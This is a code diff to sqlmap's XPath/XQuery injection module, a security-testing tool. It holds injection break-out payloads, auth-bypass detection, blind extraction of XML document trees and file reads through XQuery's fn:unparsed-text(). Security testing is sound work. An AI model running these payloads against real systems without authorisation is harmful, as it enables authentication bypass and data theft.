@@ -1,33 +1,41 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
 import re
-import time
 
 from collections import namedtuple
 
 from lib.core.common import beep
-from lib.core.common import dataToOutFile
 from lib.core.common import randomStr
 from lib.core.common import removeReflectiveValues
-from lib.core.convert import getBytes
+from lib.core.common import urldecode
 from lib.core.convert import getUnicode
 from lib.core.data import conf
 from lib.core.data import logger
 from lib.core.enums import CUSTOM_LOGGING
 from lib.core.enums import PLACE
-from lib.utils.nonsql import INCONCLUSIVE_MARK
-from lib.utils.nonsql import userDecision
-from lib.utils.nonsql import InconclusiveError
-from lib.utils.nonsql import resolveBit
-from lib.utils.nonsql import stripReflection
-from lib.utils.nonsql import sqlErrorPresent
 from lib.utils.nonsql import blockedStatus
+from lib.utils.nonsql import customPostOriginalValue
+from lib.utils.nonsql import customPostPayload
+from lib.utils.nonsql import evaluated
+from lib.utils.nonsql import INCONCLUSIVE_MARK
+from lib.utils.nonsql import InconclusiveError
 from lib.utils.nonsql import ratio as _ratio
+from lib.utils.nonsql import reportFile
+from lib.utils.nonsql import reportFinding
+from lib.utils.nonsql import reportRecords
+from lib.utils.nonsql import reportText
+from lib.utils.nonsql import resolveBit
+from lib.utils.nonsql import skipParameter
+from lib.utils.nonsql import sqlErrorPresent
+from lib.utils.nonsql import storeAbility
+from lib.utils.nonsql import stripReflection
+from lib.utils.nonsql import twinOperands
+from lib.utils.nonsql import userDecision
 from lib.utils.nonsql import userOracleActive
 from lib.core.settings import UPPER_RATIO_BOUND
 from lib.core.settings import XPATH_CHAR_MAX
@@ -43,7 +51,7 @@ from lib.core.settings import XQUERY_HARVEST_CHARS
 from lib.core.settings import XQUERY_MAX_FILE_LENGTH
 from lib.request.connect import Connect as Request
 from lib.utils.xrange import xrange
-from thirdparty.six.moves.urllib.parse import quote as _quote
+from lib.utils.nonsql import quote as _quote
 
 
 SENTINEL = randomStr(length=10, lowercase=True)
@@ -66,13 +74,14 @@ _BREAKOUT_TABLE = (
     ("') or 1=1 or ('",                        "') and 1=2 and ('",                   "') or ",          " or ('"),
     # -- single-quoted string (suffix absorbs trailing quote; predicate decisive when original value unmatched)
     ("' or '1'='1",                            "' and '1'='2",                        "' or ",           " and '1'='1"),
-    ("' or true() or '",                       "' and false() and '",                 "' or ",           " and '1'='1"),
-    ("' or 1=1 or '",                          "' and 1=2 and '",                     "' or ",           " and '1'='1"),
+    # (or predicate followed by further 'and' conditions, e.g. [name='<input>' and pass='..'])
+    ("' or true() or '",                       "' and false() and '",                 "' or ",           " or '"),
+    ("' or 1=1 or '",                          "' and 1=2 and '",                     "' or ",           " or '"),
     # -- AND context (single-quoted) -------------------------------------------------------------------------
     ("' and '1'='1",                           "' and '1'='2",                        "' and ",          " and '1'='1"),
     # -- double-quoted string (suffix absorbs trailing quote) -------------------------------------------------
     ('" or "1"="1',                            '" and "1"="2',                        '" or ',           ' and "1"="1'),
-    ('" or true() or "',                       '" and false() and "',                 '" or ',           ' and "1"="1'),
+    ('" or true() or "',                       '" and false() and "',                 '" or ',           ' or "'),
     # -- double-quoted function-argument ---------------------------------------------------------------------
     ('") or true() or ("',                     '") and false() and ("',               '") or ',          ' or ("'),
     # -- union wildcard (detection-only, no extraction) ------------------------------------------------------
@@ -107,7 +116,7 @@ Slot.__new__.__defaults__ = (None, None, None, None, None, None, None)
 
 
 def _delim(place):
-    return (conf.cookieDel or ';') if place == PLACE.COOKIE else '&'
+    return (conf.cookieDel or ';') if place == PLACE.COOKIE else (conf.paramDel or '&')
 
 
 def _confParameters(place):
@@ -118,10 +127,12 @@ def _confParameters(place):
 
 
 def _originalValue(place, parameter):
+    if place == PLACE.CUSTOM_POST:
+        return customPostOriginalValue(place, parameter)
     for segment in _confParameters(place).split(_delim(place)):
         name, _, value = segment.partition('=')
         if name.strip() == parameter:
-            return value
+            return urldecode(value, convall=True)       # Note: encoded (back) in _send()
     return conf.paramDict.get(place, {}).get(parameter) or ""
 
 
@@ -151,15 +162,18 @@ def _send(place, parameter, value):
     Temporarily mutates conf.parameters so sqlmap's normal request machinery
     (URL construction, cookies, headers, encodings) is fully preserved."""
 
-    if conf.delay:
-        time.sleep(conf.delay)
-
     old_params = conf.parameters.get(place, "")
-    # Note: POST body is sent as-is (i.e. raw '+', '&', '%' would be misinterpreted), while GET is URL encoded later on
-    conf.parameters[place] = _replaceSegment(place, parameter, _quote(value, safe="") if place == PLACE.POST else value)
+    kwargs = {"raise404": False, "silent": True}
+    if place == PLACE.CUSTOM_POST:
+        payload = customPostPayload(place, parameter, value)
+        if payload is None:
+            return None
+        kwargs["post"] = payload
+    else:
+        # Note: URL encoded value (raw '+', '&', '%' would be misinterpreted), as with other non-SQL engines (e.g. OData)
+        conf.parameters[place] = _replaceSegment(place, parameter, _quote(value, safe=""))
 
     try:
-        kwargs = {"raise404": False, "silent": True}
         if conf.verbose >= 3:
             logger.log(CUSTOM_LOGGING.PAYLOAD, "%s=%s" % (parameter, value))
         page, _, code = Request.getPage(**kwargs)
@@ -182,7 +196,8 @@ def _send(place, parameter, value):
         logger.debug("XPath probe request failed: %s" % getUnicode(ex))
         return None
     finally:
-        conf.parameters[place] = old_params
+        if place != PLACE.CUSTOM_POST:
+            conf.parameters[place] = old_params
 
 
 def _isError(page):
@@ -211,12 +226,14 @@ def _probeBackendByParserError(place, parameter):
 
     original = _originalValue(place, parameter) or "x"
     normal = _send(place, parameter, original)
+    if normal is None:
+        return None, None
 
     for suffix in ("'", '"', "')", '")', "]", "|"):
         payload = original + suffix
         broken = _send(place, parameter, payload)
 
-        if not normal or _ratio(normal, broken) >= UPPER_RATIO_BOUND:
+        if broken is None or _ratio(normal, broken) >= UPPER_RATIO_BOUND:
             continue
 
         backend = _backendFromError(broken)
@@ -235,7 +252,7 @@ def _boolean(truthy, falsy):
         return None
 
     truePage2 = truthy()
-    if _ratio(truePage, truePage2) < UPPER_RATIO_BOUND:
+    if truePage2 is None or _isError(truePage2) or _ratio(truePage, truePage2) < UPPER_RATIO_BOUND:
         return None
 
     falsePage = falsy()
@@ -243,7 +260,7 @@ def _boolean(truthy, falsy):
         return None
 
     falsePage2 = falsy()
-    if _ratio(falsePage, falsePage2) < UPPER_RATIO_BOUND:
+    if falsePage2 is None or _isError(falsePage2) or _ratio(falsePage, falsePage2) < UPPER_RATIO_BOUND:
         return None
 
     # honor an explicit user oracle (--string/--not-string/--regexp) over raw similarity
@@ -279,7 +296,11 @@ def _xpathConfirm(place, parameter, original, boundary):
     """Confirm the injection context actually evaluates XPath, not SQL. The `' or '1'='1` break-out
     family is IDENTICAL to classic SQL injection, so without a positive XPath-only proof a SQL-
     injectable parameter would false-positive as XPath. Try the whole battery (wrapped in the SAME
-    verified boundary); ANY member that flips true/false proves an XPath parser."""
+    verified boundary); ANY member that flips true/false proves an XPath parser.
+
+    Note: an OR-style boundary needs a non-matching base (just like the extraction), as otherwise the
+    original value that matches something (i.e. the usual case) keeps both sides true."""
+    original = _extractionBase(original, boundary)
     for truePred, falsePred in _XPATH_PREDICATES:
         truePayload = _makePayload(original, boundary, truePred)
         falsePayload = _makePayload(original, boundary, falsePred)
@@ -287,6 +308,16 @@ def _xpathConfirm(place, parameter, original, boundary):
                     lambda p=falsePayload: _send(place, parameter, p)) is not None:
             return True
     return False
+
+
+def _evaluated(place, parameter, template, falsePayload, wrap):
+    """Requires that a further (textually different) comparison acts the same"""
+
+    def twin():
+        first, second = twinOperands()
+        return _send(place, parameter, wrap("%s>%s" % (first, second))), _send(place, parameter, wrap("%s>%s" % (second, first)))
+
+    return evaluated(template, _send(place, parameter, falsePayload) or "", twin, _isError)
 
 
 def _detectBoolean(place, parameter):
@@ -304,12 +335,15 @@ def _detectBoolean(place, parameter):
         falseSpecific = original + falseVariant
         template = _boolean(lambda p=truePayload: _send(place, parameter, p),
                             lambda p=falseSpecific: _send(place, parameter, p))
-        if template:
+        if template is not None:
             boundary = _BREAKOUT_BOUNDARY.get(breakout)
             # an extractable (boundary-carrying) break-out shares its syntax with SQL injection;
             # require an XPath-specific confirm before accepting it, else keep looking
-            if boundary and not _xpathConfirm(place, parameter, original, boundary):
-                continue
+            if boundary:
+                # Note: page has to come from the same boundary, as e.g. ' or 1=1' matches everything, while ' and 1=1' matches only the original record
+                wrap = lambda _, boundary=boundary: _makePayload(_extractionBase(original, boundary), boundary, _)
+                if not (_evaluated(place, parameter, _send(place, parameter, wrap("true()")) or "", wrap("false()"), wrap) and _xpathConfirm(place, parameter, original, boundary)):
+                    continue
             return template, truePayload, boundary
 
     # NOTE: no bare `*`-vs-sentinel wildcard fallback. A wildcard that returns more rows than a random
@@ -378,12 +412,6 @@ class _XPathPayloadBuilder(object):
     def attributeCount(self, path, count):
         return self._make("count(%s/@*)>=%d" % (path, count))
 
-    def attributeNameStartsWith(self, path, index, prefix):
-        return self._make("starts-with(name(%s/@*[%d]),%s)" % (path, index, _xpathQuote(prefix)))
-
-    def attributeValueStartsWith(self, path, index, prefix):
-        return self._make("starts-with(string(%s/@*[%d]),%s)" % (path, index, _xpathQuote(prefix)))
-
     def textStartsWith(self, path, prefix):
         return self._make("starts-with(string(%s),%s)" % (path, _xpathQuote(prefix)))
 
@@ -435,9 +463,11 @@ def _makeOracle(place, parameter, boundary, base):
     # both models must be present, non-error, independently reproducible, and separable
     if trueModel is None or falseModel is None or _isError(trueModel) or _isError(falseModel):
         return None
-    if _ratio(trueModel, _send(place, parameter, truePayload)) < UPPER_RATIO_BOUND:
+    trueAgain = _send(place, parameter, truePayload)
+    if trueAgain is None or _isError(trueAgain) or _ratio(trueModel, trueAgain) < UPPER_RATIO_BOUND:
         return None
-    if _ratio(falseModel, _send(place, parameter, falsePayload)) < UPPER_RATIO_BOUND:
+    falseAgain = _send(place, parameter, falsePayload)
+    if falseAgain is None or _isError(falseAgain) or _ratio(falseModel, falseAgain) < UPPER_RATIO_BOUND:
         return None
     if _ratio(trueModel, falseModel) >= UPPER_RATIO_BOUND:      # indistinguishable -> can't extract
         return None
@@ -465,12 +495,13 @@ def _makeOracle(place, parameter, boundary, base):
 
 
 # Frequency-ordered charset for blind character extraction.
-# Excludes characters that are XPath metacharacters or problematic in URL context.
-_META_ORDS = set(ord(_) for _ in ("'", '"', '[', ']', '<', '>', '&', '/'))
+# Excludes characters that are problematic inside of a (XPath/XQuery) string literal.
+_META_CHARS = ("'", '"', '&')
+_META_ORDS = set(ord(_) for _ in _META_CHARS)
 _FREQ = (tuple(xrange(ord('a'), ord('z') + 1)) +
          tuple(xrange(ord('A'), ord('Z') + 1)) +
          tuple(xrange(ord('0'), ord('9') + 1)) +
-         tuple(ord(_) for _ in "@._-+ "))
+         tuple(ord(_) for _ in "@._-+ /"))
 _CHARSET = []
 for _ in _FREQ:
     if XPATH_CHAR_MIN <= _ <= XPATH_CHAR_MAX and _ not in _META_ORDS and _ not in _CHARSET:
@@ -514,7 +545,7 @@ def _inferValue(oracle, builder, path, getter, maxLen=XPATH_MAX_LENGTH):
     except InconclusiveError:
         # the oracle stayed ambiguous after retries -> ABORT this value rather than silently
         # truncate it with a wrong bit (returning None marks it unavailable, not fabricated)
-        logger.warning("XPath extraction aborted for a value (oracle inconclusive after retries)")
+        logger.warning("XPath extraction aborted for a value (responses still inconclusive after retries)")
         return None
 
     logger.debug("XPath blind inference: %d probes (length=%d)" % (probes, len(value)))
@@ -541,7 +572,7 @@ def _inferCount(oracle, builder, path, countFn, maxCount=128):
     except InconclusiveError:
         # unknown must NOT collapse to 0 (that reads as a leaf); signal it so the walker marks the
         # node partial instead of inventing a structurally-plausible but wrong empty/leaf element
-        logger.warning("XPath count inference inconclusive (oracle ambiguous after retries)")
+        logger.warning("XPath count inference aborted (responses still inconclusive after retries)")
         return None
 
 
@@ -552,12 +583,22 @@ def _inferString(oracle, builder, target, maxLen=XPATH_MAX_LENGTH, ords=None, li
     The length is bisected first, then each character is resolved by bisecting
     its index inside the ordered charset. This needs ~log2(len) requests per
     character versus the linear charset scan in _inferValue(), which matters a
-    lot when walking a whole document tree. Characters outside the charset are
-    surfaced as '?' so the rest of the value is still recovered."""
+    lot when walking a whole document tree. Characters excluded from the charset
+    literal are checked one by one, while the rest (e.g. non-ASCII) is surfaced as
+    '?' so the rest of the value is still recovered."""
+
+    def _metaChar(pos):
+        for char in _META_CHARS:
+            try:
+                if oracle.extract(builder.predicate("substring(%s,%d,1)=%s" % (target, pos, _xpathQuote(char)))):
+                    return char
+            except InconclusiveError:       # Note: e.g. a bare '&' inside of a literal is a syntax error in XQuery
+                pass
+        return "?"
 
     try:
         if not oracle.extract(builder.stringLengthAtLeast(target, 1)):
-            return None
+            return ""
 
         lo, hi = 1, maxLen
         while lo < hi:
@@ -575,7 +616,7 @@ def _inferString(oracle, builder, target, maxLen=XPATH_MAX_LENGTH, ords=None, li
         for pos in xrange(1, length + 1):
             probes += 1
             if not oracle.extract(builder.charPresent(target, pos, literal)):
-                chars.append("?")
+                chars.append(_metaChar(pos) if literal is None else "?")
                 continue
 
             clo, chi = 0, last
@@ -589,12 +630,12 @@ def _inferString(oracle, builder, target, maxLen=XPATH_MAX_LENGTH, ords=None, li
             chars.append(chr(ords[clo]))
     except InconclusiveError:
         # abort this value rather than emit a length/char chosen from an ambiguous bit
-        logger.warning("XPath string inference aborted (oracle inconclusive after retries)")
+        logger.warning("XPath string inference aborted (responses still inconclusive after retries)")
         return None
 
     value = "".join(chars)
     logger.debug("XPath blind inference: %d probes (length=%d)" % (probes, length))
-    return value or None
+    return value
 
 
 # File content carries bytes the XML-tree charset deliberately excludes (tab, newline, quotes, angle
@@ -646,19 +687,6 @@ def _xqueryFileRead(oracle, builder, path, quiet=False, maxLen=XQUERY_MAX_FILE_L
                         ords=_FILE_ORDS, literal=_FILE_LITERAL)
 
 
-def _dumpFileRead(remoteFile, content):
-    """Save an XQuery-read file to the output directory (parity with '--file-read')."""
-    try:
-        localPath = dataToOutFile(remoteFile, getBytes(content))
-    except Exception as ex:
-        logger.debug("could not save the XQuery-read file to disk: %s" % getUnicode(ex))
-        localPath = None
-    if localPath:
-        conf.dumper.rFile([localPath])
-    else:
-        conf.dumper.singleString("XQuery file read ('%s'):\n%s" % (remoteFile, content))
-
-
 def _walkTree(oracle, builder, path="/*", depth=0):
     """Recursively walk the XML tree from a given XPath expression.
     Returns a dict: {name, path, children, attributes, text} or None."""
@@ -679,17 +707,17 @@ def _walkTree(oracle, builder, path="/*", depth=0):
                              lambda b, p, c: b.childCount(p, c),
                              maxCount=32)
     if childCount is None:
-        logger.warning("element '%s' child count is inconclusive; marking node partial" % name)
+        logger.warning("number of child nodes of element '%s' is inconclusive, so it is marked as partial" % name)
     elif childCount >= 32:
-        logger.warning("element '%s' hit the 32-child cap; some child nodes may be omitted" % name)
+        logger.warning("element '%s' has at least 32 child nodes, so some of them might be omitted" % name)
 
     attrCount = _inferCount(oracle, builder, path,
                             lambda b, p, c: b.attributeCount(p, c),
                             maxCount=16)
     if attrCount is None:
-        logger.warning("element '%s' attribute count is inconclusive; some attributes may be omitted" % name)
+        logger.warning("number of attributes of element '%s' is inconclusive, so some of them might be omitted" % name)
     elif attrCount >= 16:
-        logger.warning("element '%s' hit the 16-attribute cap; some attributes may be omitted" % name)
+        logger.warning("element '%s' has at least 16 attributes, so some of them might be omitted" % name)
 
     attributes = []
     for i in xrange(1, (attrCount or 0) + 1):
@@ -757,31 +785,6 @@ def _treeToTable(node):
     return columns, [_ for _ in rows if _[3] or _[2] not in ("", "text()")]
 
 
-def _grid(columns, rows):
-    columns = [getUnicode(_) for _ in columns]
-    rows = [[getUnicode(_) for _ in row] for row in rows]
-
-    widths = []
-    for index, column in enumerate(columns):
-        width = len(column)
-        for row in rows:
-            if index < len(row):
-                width = max(width, len(getUnicode(row[index])))
-        widths.append(width)
-
-    separator = "+-" + "-+-".join("-" * _ for _ in widths) + "-+"
-
-    def line(cells):
-        return "| " + " | ".join((getUnicode(cells[index]) if index < len(cells) else "").ljust(widths[index]) for index in xrange(len(columns))) + " |"
-
-    return "\n".join([separator, line(columns), separator] + [line(row) for row in rows] + [separator])
-
-
-def _dumpTable(title, columns, rows):
-    if rows:
-        conf.dumper.singleString("%s:\n%s" % (title, _grid(columns, rows)))
-
-
 def xpathScan():
     global SENTINEL
     SENTINEL = randomStr(length=10, lowercase=True)
@@ -792,7 +795,7 @@ def xpathScan():
     logger.debug(debugMsg)
 
     if not conf.paramDict:
-        logger.error("no request parameters to test (use --data, GET params, or similar)")
+        logger.error("no parameter(s) found for testing (e.g. provide GET parameters or option '--data')")
         return
 
     tested = found = 0
@@ -800,7 +803,7 @@ def xpathScan():
 
     for place in (_ for _ in XPATH_PLACES if _ in conf.paramDict):
         for parameter in list(conf.paramDict[place].keys()):
-            if conf.testParameter and parameter not in conf.testParameter:
+            if skipParameter(place, parameter):
                 continue
 
             tested += 1
@@ -813,7 +816,7 @@ def xpathScan():
 
             # Phase 2: Establish a boolean oracle (authoritative)
             template, payload, boundary = _detectBoolean(place, parameter)
-            if template:
+            if template is not None:
                 if boundary and boundary.extractable:
                     backend = backendHint or "Generic XPath"
                     original = _originalValue(place, parameter) or ""
@@ -825,9 +828,9 @@ def xpathScan():
                         # detection is confirmed, but the extraction true/false models are not
                         # reliably separable - report the finding WITHOUT extracting (never emit
                         # fabricated tree data from an unstable oracle)
-                        logger.info("%s parameter '%s' is vulnerable to XPath injection (back-end: '%s'); "
-                                    "extraction disabled (true/false models not reliably separable)" % (place, parameter, backend))
-                        conf.dumper.singleString("---\nParameter: %s (%s)\n    Type: XPath injection\n    Title: XPath boolean-based blind (extraction unavailable)\n    Payload: %s\n---" % (parameter, place, payload))
+                        logger.info("%s parameter '%s' is vulnerable to XPath injection (back-end: '%s'), but "
+                                    "data extraction is disabled (true and false responses are not reliably distinguishable)" % (place, parameter, backend))
+                        reportFinding(parameter, place, "XPath injection", "XPath boolean-based blind (extraction unavailable)", payload, backend)
                         continue
                     logger.info("%s parameter '%s' is vulnerable to XPath injection (back-end: '%s')" % (place, parameter, backend))
                     slots.append(Slot(place=place, parameter=parameter, backend=backend,
@@ -840,21 +843,21 @@ def xpathScan():
                 found += 1
                 if _isPasswordParam(parameter):
                     title = "XPath auth bypass"
-                    logger.info("%s parameter '%s' allows XPath auth bypass (boolean differentiation confirmed)" % (place, parameter))
+                    logger.info("%s parameter '%s' allows XPath authentication bypass (true and false conditions produce different responses)" % (place, parameter))
                 else:
                     title = "XPath boolean-based blind (detection-only)"
                     logger.info("%s parameter '%s' is vulnerable to XPath injection (detection-only, back-end: '%s')" % (place, parameter, backendHint or "Generic XPath"))
                 if conf.beep:
                     beep()
-                conf.dumper.singleString("---\nParameter: %s (%s)\n    Type: XPath injection\n    Title: %s\n    Payload: %s=%s\n---" % (parameter, place, title, parameter, payload))
+                reportFinding(parameter, place, "XPath injection", title, payload, backendHint)
                 continue
 
             if backendHint:
-                logger.info("%s parameter '%s' reaches an XPath parser (back-end: '%s'), but no exploitable boolean oracle was established" % (place, parameter, backendHint))
+                logger.info("%s parameter '%s' reaches an XPath parser (back-end: '%s'), but no exploitable boolean-based blind injection could be established" % (place, parameter, backendHint))
 
     if not slots:
         if found:
-            logger.info("XPath injection confirmed (detection-only, no extractable boundary established)")
+            logger.info("XPath injection confirmed, but data cannot be extracted through it")
             logger.info("XPath scan complete")
             return
         if tested:
@@ -894,9 +897,11 @@ def xpathScan():
             slot = slot._replace(backend="Generic XQuery / XPath 2.0+")
 
     title = "XQuery boolean-based blind" if isXQuery else "XPath boolean-based blind"
-    conf.dumper.singleString("---\nParameter: %s (%s)\n    Type: %s injection\n    Title: %s\n    Payload: %s=%s\n---" % (slot.parameter, slot.place, "XQuery" if isXQuery else "XPath", title, slot.parameter, slot.payload))
+    reportFinding(slot.parameter, slot.place, "%s injection" % ("XQuery" if isXQuery else "XPath"), title, slot.payload, slot.backend)
 
     if isXQuery:
+        storeAbility("file")
+
         # A confirmed XQuery back-end is exploited automatically, like every other non-SQL engine: the
         # tree walk below is the data dump, and fn:unparsed-text() is the file-read impact. An explicit
         # '--file-read' overrides the harvest and is honoured verbatim instead.
@@ -905,7 +910,7 @@ def xpathScan():
             content = _xqueryFileRead(oracle, builder, conf.fileRead)
             if content:
                 logger.info("XQuery file read succeeded (%d characters)" % len(content))
-                _dumpFileRead(conf.fileRead, content)
+                reportFile("XQuery", conf.fileRead, content)
             else:
                 logger.warning("XQuery file read of '%s' failed" % conf.fileRead)
         else:
@@ -925,14 +930,13 @@ def xpathScan():
                 sample = _xqueryFileRead(oracle, builder, readable[0], quiet=True, maxLen=XQUERY_HARVEST_CHARS)
                 if sample:
                     logger.info("read the first %d characters of '%s'" % (len(sample), readable[0]))
-                    _dumpFileRead(readable[0], sample)
-                conf.dumper.singleString("XQuery: readable through fn:unparsed-text():\n%s"
-                                         % "\n".join("  %s" % _ for _ in readable))
-                logger.info("use '--file-read' to pull one of these in full")
+                    reportFile("XQuery", readable[0], sample)
+                reportText("XQuery: readable through fn:unparsed-text():\n", "Readable files", "\n".join("  %s" % _ for _ in readable))
+                logger.info("use option '--file-read' to retrieve any of these files in full")
             else:
                 logger.info("no file could be read automatically through fn:unparsed-text()")
     elif conf.fileRead:
-        logger.warning("'--file-read' needs an XQuery / XPath 2.0+ back-end; this one is XPath 1.0 only")
+        logger.warning("option '--file-read' requires an XQuery / XPath 2.0+ back-end (this one supports XPath 1.0 only)")
 
     # Blind XML tree-walking (attempted document-root traversal)
     logger.info("walking XML document tree (depth limit: %d)" % XPATH_MAX_DEPTH)
@@ -941,9 +945,9 @@ def xpathScan():
     if root:
         columns, rows = _treeToTable(root)
         logger.info("extracted %d node(s) from XML tree" % (len(rows)))
-        _dumpTable("XPath: %s parameter '%s' XML tree" % (slot.place, slot.parameter), columns, rows)
+        reportRecords("XPath: %s parameter '%s' XML tree" % (slot.place, slot.parameter), "XML document", columns, rows)
     else:
-        warnMsg = "XPath injection is confirmed but the XML tree could not be walked. "
+        warnMsg = "XPath injection is confirmed, but the XML tree could not be walked. "
         warnMsg += "This may indicate a restricted XPath context (subtree, scalar, or predicate-only)"
         logger.warning(warnMsg)
 
